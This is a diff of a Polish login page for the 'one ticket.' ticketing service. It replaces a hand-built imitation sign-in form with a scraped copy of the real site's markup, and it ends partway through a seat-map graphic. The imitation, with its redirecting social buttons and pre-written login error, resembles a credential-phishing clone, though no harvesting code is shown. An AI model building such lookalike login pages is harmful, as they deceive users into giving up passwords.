@@ -1,181 +1,52 @@
-<!DOCTYPE html>
-<html lang="pl">
-<head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Zaloguj się — one ticket.</title>
-<link rel="icon" href="favicon.svg" type="image/svg+xml">
-<style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  :root {
-    --primary: #6D28D9;
-    --primary-hover: #5B21B6;
-    --text: #111827;
-    --muted: #6B7280;
-    --border: #E5E7EB;
-    --bg: #F9FAFB;
-  }
-  body {
-    font-family: 'Plus Jakarta Sans', 'Segoe UI', system-ui, -apple-system, sans-serif;
-    background: var(--bg); color: var(--text); min-height: 100vh;
-    display: flex; align-items: center; justify-content: center; padding: 24px;
-  }
-  .card {
-    background: #fff; border: 1px solid var(--border); border-radius: 16px;
-    max-width: 980px; width: 100%; overflow: hidden; display: grid;
-    grid-template-columns: 1fr 1fr; min-height: 560px;
-    box-shadow: 0 10px 30px rgba(17,24,39,.08);
-  }
-  .left { padding: 48px 40px; display: flex; flex-direction: column; }
-  .right { background: var(--primary); color: #fff; padding: 48px 40px;
-    display: flex; flex-direction: column; justify-content: center; gap: 16px; }
-  .logo { display: flex; align-items: center; gap: 10px; margin-bottom: 28px; text-decoration: none; }
-  .logo svg { width: 32px; height: 32px; }
-  .logo span { font-weight: 800; font-size: 18px; color: var(--text); }
-  .tabs { display: flex; gap: 8px; margin-bottom: 24px; }
-  .tabs a { text-decoration: none; font-size: 14px; font-weight: 700; padding: 8px 16px;
-    border-radius: 999px; color: var(--muted); }
-  .tabs a.active { background: #F3E8FF; color: var(--primary); }
-  h1 { font-size: 24px; font-weight: 800; margin-bottom: 24px; }
-  .social { display: flex; gap: 10px; margin-bottom: 20px; }
-  .social button { flex: 1; display: flex; align-items: center; justify-content: center; gap: 8px;
-    border: 1px solid var(--border); background: #fff; border-radius: 10px; padding: 10px;
-    font-size: 14px; font-weight: 600; cursor: pointer; color: var(--text); }
-  .divider { display: flex; align-items: center; gap: 12px; color: var(--muted); font-size: 12px; margin-bottom: 20px; }
-  .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background: var(--border); }
-  label { font-size: 13px; font-weight: 600; display: block; margin-bottom: 6px; }
-  .field { margin-bottom: 16px; }
-  input[type=email], input[type=password] {
-    width: 100%; padding: 11px 14px; border: 1px solid var(--border); border-radius: 10px;
-    font-size: 15px; font-family: inherit; outline: none; background: #fff;
-  }
-  input:focus { border-color: var(--primary); box-shadow: 0 0 0 3px rgba(109,40,217,.12); }
-  .row { display: flex; justify-content: space-between; align-items: center; margin: 4px 0 20px; font-size: 13px; }
-  .row a { color: var(--primary); text-decoration: none; font-weight: 600; }
-  .remember { display: flex; align-items: center; gap: 8px; color: var(--muted); cursor: pointer; }
-  .remember input { accent-color: var(--primary); width: 16px; height: 16px; }
-  .submit { width: 100%; background: var(--primary); color: #fff; border: 0; border-radius: 10px;
-    padding: 13px; font-size: 15px; font-weight: 700; cursor: pointer; font-family: inherit; }
-  .submit:hover { background: var(--primary-hover); }
-  .submit:disabled { opacity: .7; cursor: default; }
-  .error { display: none; background: #FEF2F2; border: 1px solid #FECACA; color: #B91C1C;
-    border-radius: 10px; padding: 10px 14px; font-size: 13px; margin-bottom: 16px; }
-  .right h2 { font-size: 26px; font-weight: 800; line-height: 1.25; }
-  .right p { opacity: .9; font-size: 15px; line-height: 1.6; }
-  .right .tag { background: rgba(255,255,255,.15); border-radius: 999px; padding: 6px 14px;
-    font-size: 12px; font-weight: 700; width: fit-content; }
-  @media (max-width: 760px) { .card { grid-template-columns: 1fr; } .right { display: none; } }
-</style>
-</head>
-<body>
-  <div class="card">
-    <div class="left">
-      <a class="logo" href="#">
-        <svg viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><rect width="32" height="32" rx="8" fill="#111827"/><path fill="#fff" d="M13.2 22q-1.7 0-3.1-.78-1.4-.78-2.23-2.14-.83-1.36-.83-3.08 0-1.75.83-3.09.83-1.35 2.23-2.1 1.4-.76 3.1-.76 1.7 0 3.1.76 1.4.75 2.23 2.1.83 1.34.83 3.09 0 1.72-.83 3.08-.83 1.36-2.23 2.14-1.4.78-3.1.78zm0-2.3q1.15 0 2.02-.5.87-.52 1.35-1.42.48-.9.48-2.06 0-1.17-.48-2.06-.48-.9-1.35-1.4-.87-.52-2.02-.52t-2.02.52q-.87.5-1.35 1.4-.48.9-.48 2.06 0 1.16.48 2.06.48.9 1.35 1.42.87.5 2.02.5zm8.13 2.16V10h2.5v12.1q0 2.35-1.4 3.63-1.4 1.27-3.9 1.27h-.35v-2.2h.45q1.35 0 2.02-.62.68-.62.68-1.82z"/></svg>
-        <span>one ticket.</span>
-      </a>
-      <div class="tabs"><a class="active" href="#">Zaloguj się</a><a href="https://app.oneticket.pl/sign-up">Zarejestruj się</a></div>
-      <h1>Zaloguj się</h1>
-      <div class="social">
-        <button type="button" onclick="location.href='https://app.oneticket.pl/sign-in'">
-          <svg width="18" height="18" viewBox="0 0 48 48"><path fill="#FFC107" d="M43.6 20.1H42V20H24v8h11.3C33.7 32.7 29.2 36 24 36c-6.6 0-12-5.4-12-12s5.4-12 12-12c3.1 0 5.9 1.2 8 3l5.7-5.7C34.5 6.1 29.5 4 24 4 13 4 4 13 4 24s9 20 20 20 20-9 20-20c0-1.3-.1-2.6-.4-3.9z"/><path fill="#FF3D00" d="M6.3 14.7l6.6 4.8C14.7 15.1 19 12 24 12c3.1 0 5.9 1.2 8 3l5.7-5.7C34.5 6.1 29.5 4 24 4 16.3 4 9.7 8.3 6.3 14.7z"/><path fill="#4CAF50" d="M24 44c5.2 0 10-2 13.6-5.2l-6.3-5.3C29.2 35.1 26.7 36 24 36c-5.2 0-9.6-3.3-11.3-8l-6.5 5C9.5 39.6 16.2 44 24 44z"/><path fill="#1976D2" d="M43.6 20.1H42V20H24v8h11.3c-.8 2.3-2.3 4.3-4.1 5.5l6.3 5.3C41 35.4 44 30.2 44 24c0-1.3-.1-2.6-.4-3.9z"/></svg>
-          Kontynuuj z kontem Google
-        </button>
-        <button type="button" onclick="location.href='https://app.oneticket.pl/sign-in'">
-          <svg width="18" height="18" viewBox="0 0 24 24"><path fill="#1877F2" d="M24 12a12 12 0 1 0-13.9 11.9v-8.4h-3V12h3V9.4c0-3 1.8-4.7 4.5-4.7 1.3 0 2.7.2 2.7.2v3h-1.5c-1.5 0-2 .9-2 1.9V12h3.3l-.5 3.5h-2.8v8.4A12 12 0 0 0 24 12z"/></svg>
-          Facebook
-        </button>
-      </div>
-      <div class="divider">lub</div>
-      <form id="loginForm" novalidate>
-        <div class="error" id="err">Nieprawidłowy e-mail lub hasło. Spróbuj ponownie.</div>
-        <div class="field">
-          <label for="email">Adres e-mail</label>
-          <input id="email" name="email" type="email" autocomplete="username" required>
-        </div>
-        <div class="field">
-          <label for="password">Hasło</label>
-          <input id="password" name="password" type="password" autocomplete="current-password" required>
-        </div>
-        <div class="row">
-          <label class="remember"><input type="checkbox" checked> Zapamiętaj mnie</label>
-          <a href="https://app.oneticket.pl/forgot-password">Nie pamiętasz hasła?</a>
-        </div>
-        <button class="submit" id="btn" type="submit">Zaloguj</button>
-      </form>
-    </div>
-    <div class="right">
-      <div class="tag">one ticket.</div>
-      <h2>Sprzedawaj bilety i terminy z jednego miejsca.</h2>
-      <p>Wydarzenia, warsztaty, wizyty i rezerwacje.</p>
-      <p>Każda wpłata ląduje na Twoim koncie Stripe w chwili zakupu.</p>
-    </div>
-  </div>
-<script>
+<!DOCTYPE html><html lang="pl" dir="ltr"><head><meta charSet="utf-8"/><meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/a45d9255b5458185.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/0dc305a1a9a0c0e6.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/bdba98876d2d5bdf.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/a2f8ab4b4102b4eb.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/20720a659c31249d.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/d2e062ad69bbb746.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/b02ba339520f07d9.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/63921da41014a41a.css" data-precedence="next"/><link rel="stylesheet" href="https://app.oneticket.pl/_next/static/css/731c308fb60e42f2.css" data-precedence="next"/><link rel="preload" as="script" fetchPriority="low" href="https://app.oneticket.pl/_next/static/chunks/webpack-8a663c18f54cf004.js"/><link rel="preload" href="https://www.googletagmanager.com/gtag/js?id=GTM-NWL94K6" as="script"/><meta name="app-version" content="2.3.1"/><meta name="app-env" content="prod"/><link rel="preload" href="https://app.oneticket.pl/fonts/plus-jakarta-sans-latin.woff2" as="font" type="font/woff2" crossorigin="anonymous"/><meta name="theme-color" content="#6D28D9"/><title>One Ticket</title><meta name="description" content="Kupuj i sprzedawaj bilety na swoje wydarzenia. Proste narzędzie do sprzedawania biletów online."/><meta name="robots" content="noindex, nofollow"/><link rel="icon" href="/favicon.ico?d832a022997253c1" type="image/x-icon" sizes="16x16"/><link rel="icon" href="https://app.oneticket.pl/favicon.svg" type="image/svg+xml"/><link rel="icon" href="https://app.oneticket.pl/favicon.ico" sizes="48x48"/><meta name="sentry-trace" content="afbf13e54f854558bc894da02de77432-96abd3d5cc18068a-1"/><meta name="baggage" content="sentry-environment=prod,sentry-release=2.3.1%20(prod),sentry-public_key=b6bbbe2fb95ba580ff6968a779aa91ef,sentry-trace_id=afbf13e54f854558bc894da02de77432,sentry-org_id=4507850515415040,sentry-transaction=%2Fsign-in,sentry-sampled=true,sentry-sample_rand=0.7930429871884153,sentry-sample_rate=1"/></head><body class="env-prod light bg-background text-foreground"><div hidden=""><!--$--><!--/$--></div><noscript><iframe src="https://www.googletagmanager.com/ns.html?id=GTM-NWL94K6" height="0" width="0" style="display:none;visibility:hidden"></iframe></noscript><div data-react-aria-top-layer="true"><section aria-label="Notifications alt+T" tabindex="-1" aria-live="polite" aria-relevant="additions text" aria-atomic="false"></section></div><div class="isolate"><div data-overlay-container="true"><!--$--><!--/$--><!--$?--><template id="B:0"></template><!--/$--></div></div><div hidden id="S:0"><div class="ot-auth-page"><div class="ot-auth-content"><div class="ot-auth-header"><a class="ot-auth-logo" href="/"><svg xmlns="http://www.w3.org/2000/svg" aria-label="one ticket." viewBox="0 0 727.18 120"><path fill="#111827" d="M45.722 120q-12.64 0-23.017-5.774-10.377-5.773-16.541-15.838Q0 88.322 0 75.527q0-12.952 6.164-22.94 6.164-9.986 16.54-15.76 10.378-5.774 23.018-5.774t22.939 5.774 16.463 15.76 6.163 22.94q0 12.795-6.163 22.86-6.164 10.066-16.463 15.84T45.72 120m0-21.066q6.398 0 11.157-2.965t7.49-8.27T67.1 75.526t-2.73-12.094q-2.732-5.228-7.49-8.27-4.76-3.043-11.158-3.043t-11.236 3.043q-4.837 3.042-7.568 8.27t-2.73 12.094 2.73 12.171 7.568 8.27q4.838 2.966 11.236 2.966m52.275 19.193V32.926h21.847v10.299q2.965-5.462 8.426-8.583 6.554-3.589 15.45-3.589 9.674 0 16.93 4.058t11.314 11.313 4.057 16.931v54.772h-23.407V68.35q0-4.994-1.95-8.583-1.951-3.59-5.462-5.618t-8.193-2.028q-4.525 0-8.114 2.028t-5.54 5.618-1.95 8.583v49.778ZM225.487 120q-13.575 0-23.562-6.008t-15.45-16.15-5.46-22.471q0-12.796 5.695-22.783t15.37-15.761q9.676-5.774 21.847-5.774 10.143 0 17.946 3.2 7.802 3.198 13.186 8.972 5.383 5.774 8.192 13.342t2.809 16.463q0 2.497-.234 4.915-.234 2.42-.859 4.136h-59.61q.313 3.277 1.561 6.085 2.34 5.462 7.178 8.505t11.704 3.043q6.242 0 10.689-2.497t6.944-6.866l18.726 8.895q-2.497 6.242-7.88 10.923-5.384 4.681-12.719 7.256T225.488 120m-19.661-55.085h35.422q-.156-2.028-.78-3.9-1.716-5.15-6.008-8.193-4.29-3.043-10.533-3.043-6.086 0-10.455 2.965-4.37 2.965-6.554 8.738-.624 1.56-1.092 3.433m133.576 54.149q-11.236 0-17.321-6.554t-6.086-18.726V46.19h-15.449V34.486h3.901q5.306 0 8.427-3.51 3.12-3.512 3.12-8.817v-7.022h11.704v19.35h18.414V46.19h-18.414v47.594q0 4.213 1.249 7.412 1.248 3.2 4.291 5.072t8.192 1.872q1.249 0 2.965-.156 1.717-.156 2.965-.312v10.455q-1.872.469-4.213.703-2.34.234-3.745.234m21.534-.937v-83.64h11.704v83.64Zm0-99.09V1.874h11.704v17.165ZM427.88 120q-12.327 0-21.69-5.774-9.363-5.773-14.669-15.682-5.305-9.91-5.305-22.393t5.305-22.315q5.306-9.83 14.669-15.527 9.363-5.695 21.69-5.695 7.803 0 14.669 2.809 6.866 2.808 12.171 7.568 5.306 4.76 7.959 11.001l-10.611 5.462q-3.121-6.71-9.52-10.923-6.397-4.214-14.668-4.214t-14.902 4.136-10.455 11.391Q398.7 67.1 398.7 76.307q0 9.05 3.823 16.307t10.455 11.47 14.902 4.212 14.59-4.213 9.598-11.235l10.61 5.774q-2.652 6.085-7.958 10.923-5.305 4.837-12.171 7.646T427.88 120m48.375-1.873V0h11.703v76.931l41.977-42.445h15.137l-32.77 33.55 35.734 50.091h-14.044L503.875 76.62l-15.917 16.385v25.123ZM591.26 120q-11.703 0-21.144-5.696t-14.902-15.682-5.462-22.627 5.306-22.393q5.305-9.753 14.434-15.37 9.129-5.618 20.52-5.618 9.05 0 16.15 3.355 7.101 3.355 12.094 9.05 4.994 5.696 7.647 12.796t2.653 14.59q0 1.561-.156 3.512-.157 1.95-.469 3.979h-65.851q.156 7.646 3.433 13.576 3.9 7.49 10.845 11.548 6.944 4.057 14.902 4.057 9.207 0 15.449-4.37 6.242-4.369 10.143-10.923l9.987 5.306q-2.497 5.617-7.646 10.377-5.15 4.76-12.25 7.646T591.261 120m-29.024-51.027h53.836q0-5.774-2.34-10.768-3.434-6.71-9.676-10.689t-14.044-3.979q-7.802 0-14.434 4.057T565.202 58.83q-2.341 4.525-2.965 10.143m111.885 50.09q-11.235 0-17.321-6.553-6.086-6.554-6.086-18.726V46.19h-15.448V34.486h3.9q5.306 0 8.427-3.51 3.121-3.512 3.121-8.817v-7.022h11.704v19.35h18.413V46.19H662.42v47.594q0 4.213 1.248 7.412 1.248 3.2 4.291 5.072t8.193 1.872q1.248 0 2.965-.156t2.965-.312v10.455q-1.873.469-4.214.703-2.34.234-3.745.234"></path><path fill="#6D28D9" d="M703.771 118.127V94.72h23.407v23.407Z"></path></svg></a></div><div class="ot-auth-form"><div class="ot-tabs"><a class="ot-tabs-tab ot-tabs-tab-active" href="/sign-in">Zaloguj się</a><a class="ot-tabs-tab" href="/sign-up">Zarejestruj się</a></div><div class="ot-text-separator"><div class="ot-separator"></div>lub<div class="ot-separator"></div></div><div class="flex justify-center items-center w-full h-[100px]"><div aria-label="Loading" class="relative inline-flex flex-col gap-2 items-center justify-center"><div class="relative flex w-8 h-8"><i class="absolute w-full h-full rounded-full border-3 border-b-primary animate-spinner-ease-spin border-solid border-t-transparent border-l-transparent border-r-transparent"></i><i class="absolute w-full h-full rounded-full border-3 border-b-primary opacity-75 animate-spinner-linear-spin border-dotted border-t-transparent border-l-transparent border-r-transparent"></i></div></div></div><form class="ot-auth-form-content"><div class="ot-auth-form-inputs"><div class="group flex flex-col data-[hidden=true]:hidden w-full font-plus-jakarta-sans" data-slot="base" data-has-elements="true" data-has-label="true" data-has-value="true"><div data-slot="input-wrapper" class="relative w-full inline-flex tap-highlight-transparent shadow-xs px-3 border-medium border-default-200 data-[hover=true]:border-default-400 group-data-[focus=true]:border-default-foreground group-data-[focus=true]:data-[hover=true]:border-default-foreground min-h-10 rounded-small flex-col items-start justify-center gap-0 !duration-150 transition-colors motion-reduce:transition-none h-14 py-2 flex-row! justify-start! items-center! outline-hidden! border-none! gap-2 shadow-[0_0_0_1px_inset]! group-data-[focus=true]:shadow-[0_0_0_2px_inset]! cursor-text !shadow-foreground-300 group-data-[focus=true]:!shadow-primary-500" style="cursor:text"><div class="inline-flex flex-col justify-center items-start w-full h-full"><label data-slot="label" class="absolute z-10 pointer-events-none origin-top-left shrink-0 rtl:origin-top-right subpixel-antialiased block text-foreground-500 cursor-text will-change-auto !duration-200 !ease-out motion-reduce:transition-none transition-[transform,color,left,opacity,translate,scale] group-data-[filled-within=true]:text-default-600 group-data-[filled-within=true]:pointer-events-auto group-data-[filled-within=true]:scale-85 text-small group-data-[filled-within=true]:-translate-y-[calc(50%_+_var(--heroui-font-size-small)/2_-_6px_-_var(--heroui-border-width-medium))] pe-2 max-w-full text-ellipsis overflow-hidden" id="react-aria-_R_9sqnpfivktbH1_" for="react-aria-_R_9sqnpfivktb_">Adres e-mail</label><div data-slot="inner-wrapper" class="inline-flex w-full items-center h-full box-border group-data-[has-label=true]:items-end"><input data-slot="input" data-type="email" class="w-full font-normal bg-transparent !outline-solid placeholder:text-foreground-500 focus-visible:outline-solid outline-transparent data-[has-start-content=true]:ps-1.5 data-[has-end-content=true]:pe-1.5 data-[type=color]:rounded-none file:cursor-pointer file:bg-transparent file:border-0 autofill:bg-transparent bg-clip-text dark:autofill:[-webkit-text-fill-color:hsl(var(--heroui-foreground))] [&amp;::-ms-reveal]:hidden text-small text-foreground-700 font-medium! placeholder:!text-foreground-400" type="email" autoComplete="email" tabindex="0" id="react-aria-_R_9sqnpfivktb_" aria-labelledby="react-aria-_R_9sqnpfivktbH1_" aria-describedby="react-aria-_R_9sqnpfivktbH3_ react-aria-_R_9sqnpfivktbH4_" name="email" value=""/></div></div></div></div><div class="group flex flex-col data-[hidden=true]:hidden w-full font-plus-jakarta-sans" data-slot="base" data-has-elements="true" data-has-label="true" data-has-value="true"><div data-slot="input-wrapper" class="relative w-full inline-flex tap-highlight-transparent shadow-xs px-3 border-medium border-default-200 data-[hover=true]:border-default-400 group-data-[focus=true]:border-default-foreground group-data-[focus=true]:data-[hover=true]:border-default-foreground min-h-10 rounded-small flex-col items-start justify-center gap-0 !duration-150 transition-colors motion-reduce:transition-none h-14 py-2 flex-row! justify-start! items-center! outline-hidden! border-none! gap-2 shadow-[0_0_0_1px_inset]! group-data-[focus=true]:shadow-[0_0_0_2px_inset]! cursor-text !shadow-foreground-300 group-data-[focus=true]:!shadow-primary-500" style="cursor:text"><div class="inline-flex flex-col justify-center items-start w-full h-full"><label data-slot="label" class="absolute z-10 pointer-events-none origin-top-left shrink-0 rtl:origin-top-right subpixel-antialiased block text-foreground-500 cursor-text will-change-auto !duration-200 !ease-out motion-reduce:transition-none transition-[transform,color,left,opacity,translate,scale] group-data-[filled-within=true]:text-default-600 group-data-[filled-within=true]:pointer-events-auto group-data-[filled-within=true]:scale-85 text-small group-data-[filled-within=true]:-translate-y-[calc(50%_+_var(--heroui-font-size-small)/2_-_6px_-_var(--heroui-border-width-medium))] pe-2 max-w-full text-ellipsis overflow-hidden" id="react-aria-_R_dsqnpfivktbH1_" for="react-aria-_R_dsqnpfivktb_">Hasło</label><div data-slot="inner-wrapper" class="inline-flex w-full items-center h-full box-border group-data-[has-label=true]:items-end"><input data-slot="input" data-type="password" class="w-full font-normal bg-transparent !outline-solid placeholder:text-foreground-500 focus-visible:outline-solid outline-transparent data-[has-start-content=true]:ps-1.5 data-[has-end-content=true]:pe-1.5 data-[type=color]:rounded-none file:cursor-pointer file:bg-transparent file:border-0 autofill:bg-transparent bg-clip-text dark:autofill:[-webkit-text-fill-color:hsl(var(--heroui-foreground))] text-small [&amp;::-ms-reveal]:hidden text-foreground-700 font-medium! placeholder:!text-foreground-400" type="password" autoComplete="password" tabindex="0" id="react-aria-_R_dsqnpfivktb_" aria-labelledby="react-aria-_R_dsqnpfivktbH1_" aria-describedby="react-aria-_R_dsqnpfivktbH3_ react-aria-_R_dsqnpfivktbH4_" name="password" value=""/></div></div><div class="font-plus-jakarta-sans font-bold text-[12px] text-foreground-500 group-data-[focus=true]:!text-primary-500"><button type="button" class="flex justify-center items-center text-foreground-500 hover:text-foreground-700 shrink-0" aria-label="Pokaż hasło"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="tabler-icon tabler-icon-eye "><path d="M10 12a2 2 0 1 0 4 0a2 2 0 0 0 -4 0"></path><path d="M21 12c-2.4 4 -5.4 6 -9 6c-3.6 0 -6.6 -2 -9 -6c2.4 -4 5.4 -6 9 -6c3.6 0 6.6 2 9 6"></path></svg></button></div></div></div><div class="ot-checkbox-box"><div class="ot-checkbox-label"><button type="button" class="ot-checkbox ot-checkbox-large ot-checkbox--primary"><input style="display:none"/></button><div class="select-none h-full cursor-pointer">Zapamiętaj mnie</div></div></div></div><button type="submit" class="ot-button ot-button--primary ot-button--large" tabindex="0"><div class="absolute flex justify-center items-center w-full loader invisible"><div aria-label="Loading" class="relative inline-flex flex-col gap-2 items-center justify-center"><div class="relative flex w-5 h-5"><i class="absolute w-full h-full rounded-full border-2 border-b-current animate-spinner-ease-spin border-solid border-t-transparent border-l-transparent border-r-transparent"></i><i class="absolute w-full h-full rounded-full border-2 border-b-current opacity-75 animate-spinner-linear-spin border-dotted border-t-transparent border-l-transparent border-r-transparent"></i></div></div></div><div class="contents visible"><span class="ot-button-text">Zaloguj</span></div></button><div class="flex justify-center w-full"><a href="/forgot-password">Nie pamiętasz hasła?</a></div></form></div></div><aside class="ot-auth-aside"><div class="ot-auth-aside__inner"><svg class="ot-auth-aside__pattern" viewBox="0 0 960 1080" preserveAspectRatio="xMidYMid slice" aria-hidden="true" focusable="false"><defs><pattern id="ot-auth-tickets" x="0" y="0" width="360" height="440" patternUnits="userSpaceOnUse" patternTransform="rotate(-12)"><g><path class="ot-auth-aside__tile" d="M44,35 H238 A12,12 0 0 0 262,35 H316 A14,14 0 0 1 330,49 V171 A14,14 0 0 1 316,185 H262 A12,12 0 0 0 238,185 H44 A14,14 0 0 1 30,171 V49 A14,14 0 0 1 44,35 Z"></path><line class="ot-auth-aside__tile-perforation" x1="250" y1="55" x2="250" y2="165"></line></g><g transform="translate(180 220)"><path class="ot-auth-aside__tile-filled" d="M44,35 H238 A12,12 0 0 0 262,35 H316 A14,14 0 0 1 330,49 V171 A14,14 0 0 1 316,185 H262 A12,12 0 0 0 238,185 H44 A14,14 0 0 1 30,171 V49 A14,14 0 0 1 44,35 Z"></path><line class="ot-auth-aside__tile-perforation" x1="250" y1="55" x2="250" y2="165"></line><text class="ot-auth-aside__tile-mark" x="290" y="125" text-anchor="middle">o.</text></g></pattern></defs><rect width="960" height="1080" fill="url(#ot-auth-tickets)"></rect></svg><div class="ot-auth-aside__slides"><div class="ot-auth-aside__slide" data-current="true" aria-hidden="false"><div class="ot-auth-aside__scene"><div class="ot-auth-aside__ticket"><svg class="ot-auth-aside__ticket-shape" viewBox="0 0 520 260" aria-hidden="true" focusable="false"><path d="M20,0 H362 A18,18 0 0 0 398,0 H500 A20,20 0 0 1 520,20 V240 A20,20 0 0 1 500,260 H398 A18,18 0 0 0 362,260 H20 A20,20 0 0 1 0,240 V20 A20,20 0 0 1 20,0 Z" fill="#fff"></path><line class="ot-auth-aside__ticket-perforation" x1="380" y1="30" x2="380" y2="230"></line></svg><div class="ot-auth-aside__ticket-body"><span class="ot-auth-aside__wordmark">one<span class="ot-auth-aside__wordmark-light">ticket</span><span class="ot-auth-aside__wordmark-dot">.</span></span><span class="ot-auth-aside__ticket-caption">Bilety na wydarzenia
+i oferty terminowe</span></div><div class="ot-auth-aside__ticket-stub"><span class="ot-auth-aside__stub-mark">o<span class="ot-auth-aside__wordmark-dot">.</span></span></div></div></div><div class="ot-auth-aside__tagline"><p class="ot-auth-aside__tagline-title">Sprzedawaj bilety i terminy z jednego miejsca.</p><p class="ot-auth-aside__tagline-subtitle">Wydarzenia, warsztaty, wizyty i rezerwacje.</p></div></div><div class="ot-auth-aside__slide" data-current="false" aria-hidden="true"><div class="ot-auth-aside__scene"><div class="ot-auth-aside__panel" data-slide="seating"><div class="ot-auth-aside__panel-head"><div class="ot-auth-aside__panel-titles"><span class="ot-auth-aside__panel-title">Plan sali</span><span class="ot-auth-aside__panel-subtitle">Sala kameralna · 84 miejsca</span></div><div class="ot-auth-aside__segments"><span class="ot-auth-aside__segment" data-active="false">Rzędy</span><span class="ot-auth-aside__segment" data-active="true">Strefy</span><span class="ot-auth-aside__segment" data-active="false">Ceny</span></div></div><div class="ot-auth-aside__stage-bar">SCENA</div><div class="ot-auth-aside__rows"><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">A</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span></div><span class="ot-auth-aside__row-label">A</span></div><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">B</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="vip"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span><span class="ot-auth-aside__seat" data-state="vip"></span></div><span class="ot-auth-aside__row-label">B</span></div><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">C</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="picked"></span><span class="ot-auth-aside__seat" data-state="picked"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__row-label">C</span></div><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">D</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__row-label">D</span></div><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">E</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__aisle"></span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="sold"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span></div><span class="ot-auth-aside__row-label">E</span></div><div class="ot-auth-aside__row"><span class="ot-auth-aside__row-label">F</span><div class="ot-auth-aside__row-seats"><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" data-state="floor"></span><span class="ot-auth-aside__seat" 